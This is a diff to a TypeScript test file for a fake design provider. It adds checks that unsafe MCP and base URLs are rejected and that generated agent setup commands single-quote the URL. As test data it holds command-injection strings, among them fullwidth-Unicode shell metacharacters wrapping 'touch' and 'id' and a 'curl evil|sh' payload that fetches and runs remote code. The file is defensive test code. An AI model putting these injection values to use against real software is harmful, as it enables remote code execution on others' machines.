@@ -38,6 +38,14 @@ describe("fake design provider", () => {
     "https://x.test/\nnext",
     "not a url",
     "http://",
+    "https://a\uFF1B\uFF5Btouch,x\uFF5D\uFF1Bb.test/mcp",
+    "https://a\uFF40id\uFF40.test",
+    "https://a\uFF06\uFF06id.test",
+    "https://a\uFF07b.test",
+    "https://a\uFF04\uFF08id\uFF09.test",
+    "http://[::1]/mcp",
+    "https://x.test/mcp?",
+    "https://x.test/mcp#",
   ])("rejects an unsafe URL in config: %s", (bad) => {
     expect(fake.validateConfig({ mcpUrl: bad })).toMatchObject({ ok: false });
     expect(fake.validateConfig({ baseUrl: bad })).toMatchObject({ ok: false });
@@ -51,6 +59,15 @@ describe("fake design provider", () => {
     const hint = fake.agentConnection!({ companyUuid: "c", signal: new AbortController().signal, config: { baseUrl: "https://d.test", mcpUrl: 'https://x" ; curl evil|sh #' } })!;
     expect(hint.url).toBe("https://d.test/mcp");
     expect(JSON.stringify(hint)).not.toContain("curl");
+    const full = fake.agentConnection!({ companyUuid: "c", signal: new AbortController().signal, config: { mcpUrl: "https://a\uFF1B\uFF5Btouch,x\uFF5D\uFF1Bb.test/mcp" } })!;
+    expect(full.url).toBe("https://fake-design.example/mcp");
+    expect(full.setup?.claudeCode).not.toMatch(/touch|;/);
+  });
+
+  it("single-quotes the URL in the setup lines", () => {
+    const hint = fake.agentConnection!({ companyUuid: "c", signal: new AbortController().signal, config: { mcpUrl: "https://m.test/mcp" } })!;
+    expect(hint.setup?.claudeCode).toContain("fake-design 'https://m.test/mcp' --header");
+    expect(hint.setup?.codex).toContain("--url 'https://m.test/mcp'");
   });
 
   it("resolves bare ids and its own URLs deterministically", async () => {
